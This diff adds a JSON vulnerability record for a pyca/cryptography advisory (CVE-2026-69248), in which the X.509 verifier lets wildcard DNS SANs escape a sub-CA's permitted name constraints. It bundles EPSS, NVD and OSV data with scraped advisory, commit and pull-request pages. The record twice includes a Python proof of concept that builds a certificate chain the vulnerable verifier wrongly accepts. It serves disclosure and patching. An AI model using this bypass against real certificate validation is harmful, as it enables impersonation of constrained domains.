@@ -1,0 +1,302 @@
+{
+  "advisory_id": "PYSEC-2026-3554",
+  "case_id": "crypto-69248",
+  "epss": {
+    "cve_id": "CVE-2026-69248",
+    "percentile": 0.16442,
+    "probability": 0.00244,
+    "score_date": "2026-12-11"
+  },
+  "kev": null,
+  "nvd": {
+    "format": "NVD_CVE",
+    "resultsPerPage": 1,
+    "startIndex": 0,
+    "timestamp": "2026-12-12T06:39:59.023",
+    "totalResults": 1,
+    "version": "2.0",
+    "vulnerabilities": [
+      {
+        "cve": {
+          "id": "CVE-2026-69248",
+          "lastModified": "2026-10-23T21:10:00.157",
+          "published": "2026-08-03T22:16:52.550",
+          "references": [
+            {
+              "source": "security-advisories@github.com",
+              "url": "https://github.com/pyca/cryptography/commit/4d035a4225965edeffd312079a510ef25fcfdcb2"
+            },
+            {
+              "source": "security-advisories@github.com",
+              "url": "https://github.com/pyca/cryptography/pull/14888"
+            },
+            {
+              "source": "security-advisories@github.com",
+              "url": "https://github.com/pyca/cryptography/security/advisories/GHSA-m2h6-j472-rp4c"
+            },
+            {
+              "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0",
+              "url": "https://github.com/pyca/cryptography/security/advisories/GHSA-m2h6-j472-rp4c"
+            }
+          ],
+          "vulnStatus": "Awaiting Analysis"
+        }
+      }
+    ]
+  },
+  "osv_record": {
+    "affected": [
+      {
+        "database_specific": {
+          "source": "https://github.com/pypa/advisory-database/blob/main/vulns/cryptography/PYSEC-2026-3554.yaml"
+        },
+        "package": {
+          "ecosystem": "PyPI",
+          "name": "cryptography",
+          "purl": "pkg:pypi/cryptography"
+        },
+        "ranges": [
+          {
+            "events": [
+              {
+                "introduced": "0"
+              },
+              {
+                "fixed": "49.0.0"
+              }
+            ],
+            "type": "ECOSYSTEM"
+          }
+        ],
+        "versions": [
+          "0.1",
+          "0.2",
+          "0.2.1",
+          "0.2.2",
+          "0.3",
+          "0.4",
+          "0.5",
+          "0.5.1",
+          "0.5.2",
+          "0.5.3",
+          "0.5.4",
+          "0.6",
+          "0.6.1",
+          "0.7",
+          "0.7.1",
+          "0.7.2",
+          "0.8",
+          "0.8.1",
+          "0.8.2",
+          "0.9",
+          "0.9.1",
+          "0.9.2",
+          "0.9.3",
+          "1.0",
+          "1.0.1",
+          "1.0.2",
+          "1.1",
+          "1.1.1",
+          "1.1.2",
+          "1.2",
+          "1.2.1",
+          "1.2.2",
+          "1.2.3",
+          "1.3",
+          "1.3.1",
+          "1.3.2",
+          "1.3.3",
+          "1.3.4",
+          "1.4",
+          "1.5",
+          "1.5.1",
+          "1.5.2",
+          "1.5.3",
+          "1.6",
+          "1.7",
+          "1.7.1",
+          "1.7.2",
+          "1.8",
+          "1.8.1",
+          "1.8.2",
+          "1.9",
+          "2.0",
+          "2.0.1",
+          "2.0.2",
+          "2.0.3",
+          "2.1",
+          "2.1.1",
+          "2.1.2",
+          "2.1.3",
+          "2.1.4",
+          "2.2",
+          "2.2.1",
+          "2.2.2",
+          "2.3",
+          "2.3.1",
+          "2.4",
+          "2.4.1",
+          "2.4.2",
+          "2.5",
+          "2.6",
+          "2.6.1",
+          "2.7",
+          "2.8",
+          "2.9",
+          "2.9.1",
+          "2.9.2",
+          "3.0",
+          "3.1",
+          "3.1.1",
+          "3.2",
+          "3.2.1",
+          "3.3",
+          "3.3.1",
+          "3.3.2",
+          "3.4",
+          "3.4.1",
+          "3.4.2",
+          "3.4.3",
+          "3.4.4",
+          "3.4.5",
+          "3.4.6",
+          "3.4.7",
+          "3.4.8",
+          "35.0.0",
+          "36.0.0",
+          "36.0.1",
+          "36.0.2",
+          "37.0.0",
+          "37.0.1",
+          "37.0.2",
+          "37.0.3",
+          "37.0.4",
+          "38.0.0",
+          "38.0.1",
+          "38.0.2",
+          "38.0.3",
+          "38.0.4",
+          "39.0.0",
+          "39.0.1",
+          "39.0.2",
+          "40.0.0",
+          "40.0.1",
+          "40.0.2",
+          "41.0.0",
+          "41.0.1",
+          "41.0.2",
+          "41.0.3",
+          "41.0.4",
+          "41.0.5",
+          "41.0.6",
+          "41.0.7",
+          "42.0.0",
+          "42.0.1",
+          "42.0.2",
+          "42.0.3",
+          "42.0.4",
+          "42.0.5",
+          "42.0.6",
+          "42.0.7",
+          "42.0.8",
+          "43.0.0",
+          "43.0.1",
+          "43.0.3",
+          "44.0.0",
+          "44.0.1",
+          "44.0.2",
+          "44.0.3",
+          "45.0.0",
+          "45.0.1",
+          "45.0.2",
+          "45.0.3",
+          "45.0.4",
+          "45.0.5",
+          "45.0.6",
+          "45.0.7",
+          "46.0.0",
+          "46.0.1",
+          "46.0.2",
+          "46.0.3",
+          "46.0.4",
+          "46.0.5",
+          "46.0.6",
+          "46.0.7",
+          "47.0.0",
+          "48.0.0",
+          "48.0.1"
+        ]
+      }
+    ],
+    "aliases": [
+      "CVE-2026-69248",
+      "GHSA-m2h6-j472-rp4c"
+    ],
+    "details": "### Summary\nIf an intermediate constrained CA permits the DNS name `foo.example.com`, and the leaf certificate has a wildcard in its DNS SAN of `*.example.com`, python-cryptography's verifier accepts which allows escaping outside of the permitted names.\n\n### PoC\n\n```\n#!/usr/bin/env python3\n\"\"\"Standalone PoC: pyca's DNSConstraint::matches admits a too-broad wildcard SAN.\n\nSetup:\n  Sub-CA permitted constraint: dNSName = foo.example.com\n  Leaf SAN:                    dNSName = *.example.com\nExpected: rejection (RFC 5280 \u00a74.2.1.10 + standard wildcard semantics).\nObserved: pyca accepts; further, asks server-verifier whether the leaf is\nauthoritative for `bar.example.com` and pyca answers yes \u2014 a sub-CA scope\nescape.\n\"\"\"\nimport datetime\nfrom cryptography import x509\nfrom cryptography.x509.oid import NameOID\nfrom cryptography.hazmat.primitives import hashes\nfrom cryptography.hazmat.primitives.asymmetric import ec\nfrom cryptography.x509.verification import (\n    PolicyBuilder, Store, ExtensionPolicy, Criticality, VerificationError,\n)\n\nnow = datetime.datetime(2027, 1, 1, tzinfo=datetime.timezone.utc)\nday = datetime.timedelta(days=1)\n\ndef build(subject, issuer, key, issuer_key, ca, exts=()):\n    b = (x509.CertificateBuilder()\n         .subject_name(subject).issuer_name(issuer)\n         .public_key(key.public_key())\n         .serial_number(x509.random_serial_number())\n         .not_valid_before(now - 30 * day)\n         .not_valid_after(now + 3650 * day)\n         .add_extension(x509.BasicConstraints(ca=ca, path_length=None), critical=True))\n    for e, c in exts:\n        b = b.add_extension(e, c)\n    return b.sign(issuer_key, hashes.SHA256())\n\n# Root\nrk = ec.generate_private_key(ec.SECP256R1())\nrn = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Test Root\")])\nroot = build(rn, rn, rk, rk, True)\n\n# Sub-CA constrained to foo.example.com\nsk = ec.generate_private_key(ec.SECP256R1())\nsn = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Sub-CA\")])\nnc = x509.NameConstraints(\n    permitted_subtrees=[x509.DNSName(\"foo.example.com\")],\n    excluded_subtrees=None,\n)\nsub = build(sn, rn, sk, rk, True, [(nc, True)])\n\n# Leaf with SAN *.example.com (over-broad relative to the constraint)\nlk = ec.generate_private_key(ec.SECP256R1())\nln = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Leaf\")])\nsan = x509.SubjectAlternativeName([x509.DNSName(\"*.example.com\")])\nleaf = build(ln, sn, lk, sk, False, [(san, False)])\n\n# Policies\nca_pol = ExtensionPolicy.permit_all().require_present(\n    x509.BasicConstraints, Criticality.AGNOSTIC, None,\n)\nee_pol = ExtensionPolicy.permit_all().require_present(\n    x509.SubjectAlternativeName, Criticality.AGNOSTIC, None,\n)\nv = (\n    PolicyBuilder()\n    .store(Store([root]))\n    .time(now)\n    .extension_policies(ca_policy=ca_pol, ee_policy=ee_pol)\n    .build_server_verifier(x509.DNSName(\"bar.example.com\"))\n)\ntry:\n    v.verify(leaf, [sub])\n    print(\"BUG: pyca trusted leaf as bar.example.com though sub-CA was constrained to foo.example.com\")\nexcept VerificationError as e:\n    print(f\"EXPECTED: VerificationError: {e}\")\n```\n\n### Impact\n\nAcceptance of invalid certificate chain.",
+    "id": "PYSEC-2026-3554",
+    "modified": "2026-08-04T14:30:26.230323446Z",
+    "published": "2026-08-04T11:34:48.085980Z",
+    "references": [
+      {
+        "type": "WEB",
+        "url": "https://github.com/pyca/cryptography/security/advisories/GHSA-m2h6-j472-rp4c"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/pyca/cryptography/pull/14888"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/pyca/cryptography/commit/4d035a4225965edeffd312079a510ef25fcfdcb2"
+      },
+      {
+        "type": "PACKAGE",
+        "url": "https://github.com/pyca/cryptography"
+      },
+      {
+        "type": "PACKAGE",
+        "url": "https://pypi.org/project/cryptography"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://github.com/advisories/GHSA-m2h6-j472-rp4c"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-69248"
+      }
+    ],
+    "schema_version": "1.8.0",
+    "severity": [
+      {
+        "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:L/VI:H/VA:N/SC:N/SI:N/SA:N/E:P",
+        "type": "CVSS_V4"
+      }
+    ],
+    "summary": "python-cryptography verifier accepts wildcard DNS names allowing escape from permittedSubtrees"
+  },
+  "pages": {
+    "https://github.com/advisories/GHSA-m2h6-j472-rp4c": {
+      "text": "python-cryptography verifier accepts wildcard DNS names allowing escape from permittedSubtrees \u00b7 CVE-2026-69248 \u00b7 GitHub Advisory Database \u00b7 GitHubpip\n\npython-cryptography verifier accepts wildcard DNS names allowing escape from permittedSubtrees\nModerate severity\nGitHub Reviewed\nPublished\nJul 31, 2026\nin\npyca/cryptography\n\u2022\nUpdated Sep 24, 2026\nPackage\ncryptography\n(pip)\nAffected versions\n>= 45.0.0, < 49.0.0\nPatched versions\n49.0.0\nDescription\nSummary\nIf an intermediate constrained CA permits the DNS name foo.example.com, and the leaf certificate has a wildcard in its DNS SAN of *.example.com, python-cryptography's verifier accepts which allows escaping outside of the permitted names.\nPoC\n#!/usr/bin/env python3\n\"\"\"Standalone PoC: pyca's DNSConstraint::matches admits a too-broad wildcard SAN.\nSetup:\nSub-CA permitted constraint: dNSName = foo.example.com\nLeaf SAN: dNSName = *.example.com\nExpected: rejection (RFC 5280 \u00a74.2.1.10 + standard wildcard semantics).\nObserved: pyca accepts; further, asks server-verifier whether the leaf is\nauthoritative for `bar.example.com` and pyca answers yes \u2014 a sub-CA scope\nescape.\n\"\"\"\nimport datetime\nfrom cryptography import x509\nfrom cryptography.x509.oid import NameOID\nfrom cryptography.hazmat.primitives import hashes\nfrom cryptography.hazmat.primitives.asymmetric import ec\nfrom cryptography.x509.verification import (\nPolicyBuilder, Store, ExtensionPolicy, Criticality, VerificationError,\n)\nnow = datetime.datetime(2027, 1, 1, tzinfo=datetime.timezone.utc)\nday = datetime.timedelta(days=1)\ndef build(subject, issuer, key, issuer_key, ca, exts=()):\nb = (x509.CertificateBuilder()\n.subject_name(subject).issuer_name(issuer)\n.public_key(key.public_key())\n.serial_number(x509.random_serial_number())\n.not_valid_before(now - 30 * day)\n.not_valid_after(now + 3650 * day)\n.add_extension(x509.BasicConstraints(ca=ca, path_length=None), critical=True))\nfor e, c in exts:\nb = b.add_extension(e, c)\nreturn b.sign(issuer_key, hashes.SHA256())\n# Root\nrk = ec.generate_private_key(ec.SECP256R1())\nrn = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Test Root\")])\nroot = build(rn, rn, rk, rk, True)\n# Sub-CA constrained to foo.example.com\nsk = ec.generate_private_key(ec.SECP256R1())\nsn = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Sub-CA\")])\nnc = x509.NameConstraints(\npermitted_subtrees=[x509.DNSName(\"foo.example.com\")],\nexcluded_subtrees=None,\n)\nsub = build(sn, rn, sk, rk, True, [(nc, True)])\n# Leaf with SAN *.example.com (over-broad relative to the constraint)\nlk = ec.generate_private_key(ec.SECP256R1())\nln = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME, \"Leaf\")])\nsan = x509.SubjectAlternativeName([x509.DNSName(\"*.example.com\")])\nleaf = build(ln, sn, lk, sk, False, [(san, False)])\n# Policies\nca_pol = ExtensionPolicy.permit_all().require_present(\nx509.BasicConstraints, Criticality.AGNOSTIC, None,\n)\nee_pol = ExtensionPolicy.permit_all().require_present(\nx509.SubjectAlternativeName, Criticality.AGNOSTIC, None,\n)\nv = (\nPolicyBuilder()\n.store(Store([root]))\n.time(now)\n.extension_policies(ca_policy=ca_pol, ee_policy=ee_pol)\n.build_server_verifier(x509.DNSName(\"bar.example.com\"))\n)\ntry:\nv.verify(leaf, [sub])\nprint(\"BUG: pyca trusted leaf as bar.example.com though sub-CA was constrained to foo.example.com\")\nexcept VerificationError as e:\nprint(f\"EXPECTED: VerificationError: {e}\")\nImpact\nAcceptance of invalid certificate chain.\nReferences\nGHSA-m2h6-j472-rp4c\npyca/cryptography#14888\npyca/cryptography@4d035a4\nhttps://nvd.nist.gov/vuln/detail/CVE-2026-69248\npyca/cryptography@286c89128\nhttps://github.com/pypa/advisory-database/tree/main/vulns/cryptography/PYSEC-2026-3554.yaml\nalex\npublished to\npyca/cryptography\nJul 31, 2026\nPublished to the GitHub Advisory Database\nAug 3, 2026\nReviewed\nAug 3, 2026\nPublished by the National Vulnerability Database\nAug 3, 2026\nLast updated\nSep 24, 2026\nSeverity\nModerate\n6.9\nCVSS overall score\nThis score calculates overall vulnerability severity from 0 to 10 and is based on the Common Vulnerability Scoring System (CVSS).\n/ 10\nCVSS v4 base metrics\nExploitability Metrics\nAttack Vector\nNetwork\nAttack Complexity\nLow\nAttack Requirements\nPresent\nPrivileges Required\nNone\nUser interaction\nNone\nVulnerable System Impact Metrics\nConfidentiality\nLow\nIntegrity\nHigh\nAvailability\nNone\nSubsequent System Impact Metrics\nConfidentiality\nNone\nIntegrity\nNone\nAvailability\nNone\nLearn more about base metrics\nCVSS v4 base metrics\nExploitability Metrics\nAttack Vector:\nThis metric reflects the context by which vulnerability exploitation is possible. This metric value (and consequently the resulting severity) will be larger the more remote (logically, and physically) an attacker can be in order to exploit the vulnerable system. The assumption is that the number of potential attackers for a vulnerability that could be exploited from across a network is larger than the number of potential attackers that could exploit a vulnerability requiring physical access to a device, and therefore warrants a greater severity.\nAttack Complexity:\nThis metric captures measurable actions that must be taken by the attacker to actively evade or circumvent existing built-in security-enhancing conditions in order to obtain a working exploit. These are conditions whose primary purpose is to increase security and/or increase exploit engineering complexity. A vulnerability exploitable without a target-specific variable has a lower complexity than a vulnerability that would require non-trivial customization. This metric is meant to capture security mechanisms utilized by the vulnerable system.\nAttack Requirements:\nThis metric captures the prerequisite deployment and execution conditions or variables of the vulnerable system that enable the attack. These differ from security-enhancing techniques/technologies (ref Attack Complexity) as the primary purpose of these conditions is not to explicitly mitigate attacks, but rather, emerge naturally as a consequence of the deployment and execution of the vulnerable system.\nPrivileges Required:\nThis metric describes the level of privileges an attacker must possess prior to successfully exploiting the vulnerability. The method by which the attacker obtains privileged credentials prior to the attack (e.g., free trial accounts), is outside the scope of this metric. Generally, self-service provisioned accounts do not constitute a privilege requirement if the attacker can grant themselves privileges as part of the attack.\nUser interaction:\nThis metric captures the requirement for a human user, other than the attacker, to participate in the successful compromise of the vulnerable system. This metric determines whether the vulnerability can be exploited solely at the will of the attacker, or whether a separate user (or user-initiated process) must participate in some manner.\nVulnerable System Impact Metrics\nConfidentiality:\nThis metric measures the impact to the confidentiality of the information managed by the VULNERABLE SYSTEM due to a successfully exploited vulnerability. Confidentiality refers to limiting information access and disclosure to only authorized users, as well as preventing access by, or disclosure to, unauthorized ones.\nIntegrity:\nThis metric measures the impact to integrity of a successfully exploited vulnerability. Integrity refers to the trustworthiness and veracity of information. Integrity of the VULNERABLE SYSTEM is impacted when an attacker makes unauthorized modification of system data. Integrity is also impacted when a system user can repudiate critical actions taken in the context of the system (e.g. due to insufficient logging).\nAvailability:\nThis metric measures the impact to the availability of the VULNERABLE SYSTEM resulting from a successfully exploited vulnerability. While the Confidentiality and Integrity impact metrics apply to the loss of confidentiality or integrity of data (e.g., information, files) used by the system, this metric refers to the loss of availability of the impacted system itself,"
+    },
+    "https://github.com/pyca/cryptography": {
+      "text": "GitHub - pyca/cryptography: cryptography is a package designed to expose cryptographic primitives and recipes to Python developers. \u00b7 GitHub\n\nRepository navigation\ncryptography\nPublic\nNotificationsYou must be signed in to change notification settings\nFork1.9k (1.9k)\nStar7.9k (7.9k)You must be signed in to star a repository\nAbout\ncryptography is a package designed to expose cryptographic primitives and recipes to Python developers.\ncryptography.io\nTopics\ncryptographypython\nResources\nReadme\nLicense and 2 other licenses found\nContributing\nContributing\nActivity\nCustom properties\nStars\n7.9k stars\nWatchers\n134 watching\nForks\n1.9k forks\nReport repository\nmain\nBranchesTags\nGo to file\nCode\nOpen more actions menu\nLatest commit\nHistory\n16,314 Commits\n16,314 Commits\nFolders and files\nNameName\nLast commit message\nLast commit date\n.github\n.github\ndocs\ndocs\nsrc\nsrc\ntests\ntests\nvectors\nvectors\n.gitattributes\n.gitattributes\n.gitignore\n.gitignore\n.readthedocs.yml\n.readthedocs.yml\nAGENTS.md\nAGENTS.md\nCHANGELOG.rst\nCHANGELOG.rst\nCLAUDE.md\nCLAUDE.md\nCONTRIBUTING.rst\nCONTRIBUTING.rst\nCargo.lock\nCargo.lock\nCargo.toml\nCargo.toml\nLICENSE\nLICENSE\nLICENSE.APACHE\nLICENSE.APACHE\nLICENSE.BSD\nLICENSE.BSD\nREADME.rst\nREADME.rst\nci-constraints-requirements.txt\nci-constraints-requirements.txt\nnoxfile.py\nnoxfile.py\npyproject.toml\npyproject.toml\nrelease.py\nrelease.py\nView all files\nRepository files navigation\npyca/cryptography\ncryptography is a package which provides cryptographic recipes and\nprimitives to Python developers. Our goal is for it to be your \"cryptographic\nstandard library\". It supports Python 3.9+ and PyPy3 7.3.11+.\ncryptography includes both high level recipes and low level interfaces to\ncommon cryptographic algorithms such as symmetric ciphers, message digests, and\nkey derivation functions. For example, to encrypt something with\ncryptography's high level symmetric encryption recipe:\n>>> from cryptography.fernet import Fernet\n>>> # Put this somewhere safe!\n>>> key = Fernet.generate_key()\n>>> f = Fernet(key)\n>>> token = f.encrypt(b\"A really secret message. Not for prying eyes.\")\n>>> token\nb'...'\n>>> f.decrypt(token)\nb'A really secret message. Not for prying eyes.'\nYou can find more information in the documentation.\nYou can install cryptography with:\n$ pip install cryptography\nFor full details see the installation documentation.\nDiscussion\nIf you run into bugs, you can file them in our issue tracker.\nWe maintain a cryptography-dev mailing list for development discussion.\nYou can also join #pyca on irc.libera.chat to ask questions or get\ninvolved.\nSecurity\nNeed to report a security issue? Please consult our security reporting\ndocumentation.\nAbout\ncryptography is a package designed to expose cryptographic primitives and recipes to Python developers.\ncryptography.io\nTopics\ncryptographypython\nResources\nReadme\nLicense and 2 other licenses found\nContributing\nContributing\nActivity\nCustom properties\nStars\n7.9k stars\nWatchers\n134 watching\nForks\n1.9k forks\nReport repository\nReleases\nUsed by\nContributors\nLanguages"
+    },
+    "https://github.com/pyca/cryptography/commit/4d035a4225965edeffd312079a510ef25fcfdcb2": {
+      "text": "x509: distinguish NC kinds when evaluating wildcard DNS SANs (#14888) \u00b7 pyca/cryptography@4d035a4 \u00b7 GitHub\n\nRepository navigation\nCommit 4d035a4\nBrowse filesBrowse the repository at this point in the historyBrowse files\nwoodruffw\nauthored\nx509: distinguish NC kinds when evaluating wildcard DNS SANs (#14888)\n* x509: distinguish NC kinds when evaluating wildcard DNS SANs\n* Bump x509-limbo\n1 parent b3f077f commit 4d035a4\nCopy full SHA for 4d035a4\n3 files changed\n+147-65Lines changed: 147 additions & 65 deletions\nFile tree\nExpand file treeCollapse file tree\nOpen diff view settings\nFilter options\n.github/actions/fetch-vectors\naction.yml\nsrc/rust/cryptography-x509-verification/src\nlib.rs\ntypes.rs\nExpand file treeCollapse file tree\nOpen diff view settings\nCollapse file\n\u200e.github/actions/fetch-vectors/action.yml\u200e\nCopy file name to clipboardExpand all lines: .github/actions/fetch-vectors/action.yml\n+2-2Lines changed: 2 additions & 2 deletions\nOriginal file line numberDiff line numberDiff line change\n@@ -17,6 +17,6 @@ runs:\n1717\nwith:\n1818\nrepository: \"C2SP/x509-limbo\"\n1919\npath: \"x509-limbo\"\n20-\n# Latest commit on the x509-limbo main branch, as of May 05, 2026.\n21-\nref: \"5669a4d8097f7f9ecd871a5fbe87fe81e1f0235e\" # x509-limbo-ref\n20+\n# Latest commit on the x509-limbo main branch, as of May 21, 2026.\n21+\nref: \"feb7caccc1afaa9d7e63ee8d7f81e6ce8b199510\" # x509-limbo-ref\n2222\npersist-credentials: false\nCollapse file\n\u200esrc/rust/cryptography-x509-verification/src/lib.rs\u200e\nCopy file name to clipboardExpand all lines: src/rust/cryptography-x509-verification/src/lib.rs\n+34-9Lines changed: 34 additions & 9 deletions\nOriginal file line numberDiff line numberDiff line change\n@@ -147,6 +147,7 @@ impl<'a, 'chain> NameChain<'a, 'chain> {\n147147\n148148\nfn evaluate_single_constraint<B: CryptoOps>(\n149149\n&self,\n150+\nkind: SubtreeKind,\n150151\nconstraint: &GeneralName<'chain>,\n151152\nsan: &GeneralName<'chain>,\n152153\nbudget: &mut Budget,\n@@ -155,14 +156,18 @@ impl<'a, 'chain> NameChain<'a, 'chain> {\n155156\n156157\nmatch (constraint, san) {\n157158\n(GeneralName::DNSName(constraint), GeneralName::DNSName(name)) => {\n158-\n// NOTE: A DNS SAN can be a wildcard pattern instead of a normal DNS name.\n159-\n// These are handled by matching unconditionally on the inner name,\n160-\n// since a NC of `foo.com` will match both `foo.com` and any arbitrarily deep\n161-\n// subdomain of `foo.com`, where a wildcard SAN like `*.foo.com` will only\n162-\n// match exactly one subdomain of `foo.com`. Therefore, the NC's matching\n163-\n// set is a strict superset of any possible wildcard SAN pattern.\n159+\n// NOTE: A DNS SAN can be a wildcard pattern (e.g. `*.foo.com`)\n160+\n// rather than an ordinary DNS name. A wildcard represents a\n161+\n// *set* of names, so the check depends on which subtree we're\n162+\n// evaluating: a `permittedSubtrees` constraint must contain\n163+\n// *every* name the wildcard can expand to, whereas an\n164+\n// `excludedSubtrees` constraint matches if it overlaps the\n165+\n// wildcard at all. We dispatch on `kind` accordingly.\n164166\nmatch (DNSConstraint::new(constraint.0), DNSPattern::new(name.0)) {\n165-\n(Some(constraint), Some(name)) => Ok(Applied(constraint.matches(&name))),\n167+\n(Some(constraint), Some(name)) => Ok(Applied(match kind {\n168+\nSubtreeKind::Permitted => constraint.permits(&name),\n169+\nSubtreeKind::Excluded => constraint.excludes(&name),\n170+\n})),\n166171\n(_, None) => Err(ValidationError::new(ValidationErrorKind::Other(format!(\n167172\n\"unsatisfiable DNS name constraint: malformed SAN {}\",\n168173\nname.0\n@@ -232,7 +237,12 @@ impl<'a, 'chain> NameChain<'a, 'chain> {\n232237\nlet mut permit = true;\n233238\nif let Some(permitted_subtrees) = &constraints.permitted_subtrees {\n234239\nfor p in permitted_subtrees.clone() {\n235-\nlet status = self.evaluate_single_constraint(&p.base, &san, budget)?;\n240+\nlet status = self.evaluate_single_constraint(\n241+\nSubtreeKind::Permitted,\n242+\n&p.base,\n243+\n&san,\n244+\nbudget,\n245+\n)?;\n236246\nif status.is_applied() {\n237247\npermit = status.is_match();\n238248\nif permit {\n@@ -250,7 +260,12 @@ impl<'a, 'chain> NameChain<'a, 'chain> {\n250260\n251261\nif let Some(excluded_subtrees) = &constraints.excluded_subtrees {\n252262\nfor e in excluded_subtrees.clone() {\n253-\nlet status = self.evaluate_single_constraint(&e.base, &san, budget)?;\n263+\nlet status = self.evaluate_single_constraint(\n264+\nSubtreeKind::Excluded,\n265+\n&e.base,\n266+\n&san,\n267+\nbudget,\n268+\n)?;\n254269\nif status.is_match() {\n255270\nreturn Err(ValidationError::new(ValidationErrorKind::Other(\n256271\n\"excluded name constraint matched SAN\".into(),\n@@ -284,6 +299,16 @@ struct ChainBuilder<'a, 'chain, B: CryptoOps> {\n284299\nstore: &'a Store<'chain, B>,\n285300\n}\n286301\n302+\n/// Identifies which kind of name constraint subtree a SAN is being evaluated\n303+\n/// against. The two subtree kinds use different matching semantics for\n304+\n/// wildcard DNS SANs (containment vs. overlap); see [`DNSConstraint::permits`]\n305+\n/// and [`DNSConstraint::excludes`].\n306+\n#[derive(Clone, Copy)]\n307+\nenum SubtreeKind {\n308+\nPermitted,\n309+\nExcluded,\n310+\n}\n311+\n287312\n// When applying a name constraint, we need to distinguish between a few different scenarios:\n288313\n// * `Applied(true)`: The name constraint is the same type as the SAN and matches.\n289314\n// * `Applied(false)`: The name constraint is the same type as the SAN and does not match.\nCollapse file\n\u200esrc/rust/cryptography-x509-verification/src/types.rs\u200e\nCopy file name to clipboardExpand all lines: src/rust/cryptography-x509-verification/src/types.rs\n+111-54Lines changed: 111 additions & 54 deletions\nOriginal file line numberDiff line numberDiff line change\n@@ -150,44 +150,69 @@ impl<'a> DNSConstraint<'a> {\n150150\nDNSName::new(pattern).map(Self)\n151151\n}\n152152\n153-\n/// Returns true if this `DNSConstraint` matches the given `DNSPattern`.\n153+\n/// Returns true if the given exact `DNSName` falls within this\n154+\n/// constraint's subtree.\n154155\n///\n155-\n/// Constraint matching is defined by RFC 5280: any DNS name that can\n156-\n/// be constructed by simply adding zero or more labels to the left-hand\n157-\n/// side of the name satisfies the name constraint.\n156+\n/// Per RFC 5280, a name satisfies the constraint if it can be constructed\n157+\n/// by adding zero or more labels to the left-hand side of the constraint's\n158+\n/// name (i.e. it is the constraint's name, or a subdomain of it).\n159+\nfn contains(&self, name: &DNSName<'_>) -> bool {\n160+\n// NOTE: This may seem like an obtuse way to perform label matching,\n161+\n// but it saves us a few allocations: doing a substring check instead\n162+\n// would require us to clone each string and do case normalization.\n163+\n// Note also that we check the length in advance: Rust's zip\n164+\n// implementation terminates with the shorter iterator, so we need\n165+\n// to first check that the candidate name is at least as long as\n166+\n// the constraint it's matching against.\n167+\nname.as_str().len() >= self.0.as_str().len()\n168+\n&& self\n169+\n.0\n170+\n.rlabels()\n171+\n.zip(name.rlabels())\n172+\n.all(|(a, o)| a.eq_ignore_ascii_case(o))\n173+\n}\n174+\n175+\n/// Returns true if the given `DNSPattern` is permitted by this constraint,\n176+\n/// for use with a `permittedSubtrees` name constraint.\n158177\n///\n159-\n/// On top of what RFC 5280 specifies, we define behavior for wildcard\n160-\n/// patterns (which are not covered by RFC 5280): a wildcard pattern\n161-\n/// matches a constraint if the pattern matches the constraint's inner name,\n162-\n/// _or_ if the pattern's inner name matches the constraint.\n163-\n/// This allows us to reject DNS names like `*.example.com` when\n164-\n/// the constraint is `example.com` or `bar.example.com`.\n165-\npub fn matches(&self, name: &DNSPattern<'_>) -> bool {\n166-\nmatch name {\n167-\nDNSPattern::Exact(name) => {\n168-\n// NOTE: This may seem like an obtuse way to perform label matching,\n169-\n// but it saves us a few allocations: doing a substring check instead\n170-\n// would require us to clone each string and do case normalization."
+    },
+    "https://github.com/pyca/cryptography/pull/14888": {
+      "text": "x509: distinguish NC kinds when evaluating wildcard DNS SANs by woodruffw \u00b7 Pull Request #14888 \u00b7 pyca/cryptography \u00b7 GitHub\n\nRepository navigation\nx509: distinguish NC kinds when evaluating wildcard DNS SANs - #14888\n#14888\nMerged\nalex merged 2 commits into\nmainpyca/cryptography:mainfrom\nww/another-nc-fixpyca/cryptography:ww/another-nc-fixCopy head branch name\nMay 22, 2026\nMerged\nx509: distinguish NC kinds when evaluating wildcard DNS SANs#14888\nalex merged 2 commits into\nmainpyca/cryptography:mainfrom\nww/another-nc-fixpyca/cryptography:ww/another-nc-fixCopy head branch name\nConversation\nwoodruffw\ncommented\nMay 21, 2026\nCopy link\nCopy Markdown\nMember\nThis is like #14542, except for \"permits\" NCs.\nSorry, something went wrong.\nUh oh!\nThere was an error while loading. Please reload this page.\nAll reactions\nx509: distinguish NC kinds when evaluating wildcard DNS SANs\n74333b8\nwoodruffw\nself-assigned this\nMay 21, 2026\nwoodruffw\nmarked this pull request as ready for review\nMay 22, 2026 00:07\nBump x509-limbo\n09e75b0\nwoodruffw\nrequested a review\nfrom alex\nMay 22, 2026 00:35\nalex\napproved these changes\nMay 22, 2026\nView reviewed changes\nalex\nenabled auto-merge (squash)\nMay 22, 2026 00:39\nHide details\nView details\nalex\nmerged commit 4d035a4\ninto\nmain\nMay 22, 2026\n62 checks passed\nUh oh!\nThere was an error while loading. Please reload this page.\nalex\ndeleted the\nww/another-nc-fix\nbranch\nMay 22, 2026 00:44\nnixpkgs-security-tracker\nBot\nmentioned this pull request\nAug 4, 2026\npython3Packages.cryptography: security issues < 49.0.0 (backport needed)\nNixOS/nixpkgs#549104\nClosed\nSign up for free\nto join this conversation on GitHub.\nAlready have an account?\nSign in to comment\nReviewers\nalex\nalex approved these changes\nUh oh!\nThere was an error while loading. Please reload this page.\nAssignees\nwoodruffw\nLabels\nNone yet\nMilestone\nNo milestone\nDevelopment\nSuccessfully merging this pull request may close these issues.\nUh oh!\nThere was an error while loading. Please reload this page.\n2 participants\nAdd this suggestion to a batch that can be applied as a single commit.This suggestion is invalid because no changes were made to the code.Suggestions cannot be applied while the pull request is closed.Suggestions cannot be applied while viewing a subset of changes.Only one suggestion per line can be applied in a batch.Add this suggestion to a batch that can be applied as a single commit.Applying suggestions on deleted lines is not supported.You must change the existing code in this line in order to create a valid suggestion.Outdated suggestions cannot be applied.This suggestion has been applied or marked resolved.Suggestions cannot be applied from pending reviews.Suggestions cannot be applied on multi-line comments.Suggestions cannot be applied while the pull request is queued to merge.Suggestion cannot be applied right now. Please check 